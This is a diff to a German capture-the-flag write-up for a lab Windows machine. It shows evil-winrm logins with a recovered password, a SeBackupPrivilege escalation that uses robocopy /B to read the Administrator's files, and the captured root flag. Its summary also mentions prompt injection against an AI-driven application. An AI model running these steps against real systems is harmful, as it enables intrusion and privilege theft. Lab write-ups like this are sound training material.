@@ -96,17 +96,29 @@ Das resultierende Passwort für svc_wtbackup lautet:
 🔑 Passwort: W0rldTr@cer_B@ckup1
 
 
+
 🛠️ Schritt 5 — Lateral Movement via WinRM
 
 Mit den erbeuteten Credentials loggen wir uns per evil-winrm auf der Maschine ein:
 ```bash
 evil-winrm -i 10.129.228.203 -u svc_wtbackup -p 'W0rldTr@cer_B@ckup1'
 ```
+
 🛠️ Schritt 6 — Privilege Escalation (Root)
 
 Der Benutzer svc_wtbackup ist Mitglied der Gruppe Backup Operators. Diese Gruppe besitzt das Privileg SeBackupPrivilege, welches NTFS-Berechtigungen (ACLs) umgehen kann.
 Wir nutzen robocopy mit dem /B-Flag, um die root.txt vom Administrator-Desktop in unser Verzeichnis zu kopieren:
 ```bash
 *Evil-WinRM* PS C:\Users\svc_wtbackup\Documents> robocopy /B C:\Users\Administrator\Desktop C:\Users\svc_wtbackup\Documents root.txt
+*Evil-WinRM* PS C:\Users\svc_wtbackup\Documents> type C:\Users\svc_wtbackup\Documents\root.txt
+```
+
+🚩 Root-Flag: b9ac98473de597b4053d2bbc9657af8c
+
+🏁 Fazit
+
+Die Maschine Unclaimed ist ein Paradebeispiel für eine moderne, mehrstufige Windows-Kompromittierung. Sie kombiniert Schwachstellen in KI-gesteuerten Anwendungen (Prompt Injection) mit klassischer Datenbank-Ausnutzung (MSSQL) und Windows-Privilegien-Eskalation (Backup Operators).
+
+Gelöst von timgad794 am 07. Dezember 2026.
 *Evil-WinRM* PS C:\Users\svc_wtbackup\Documents> type C:\Users\svc_wtbackup\Documents\root.txt
 ```
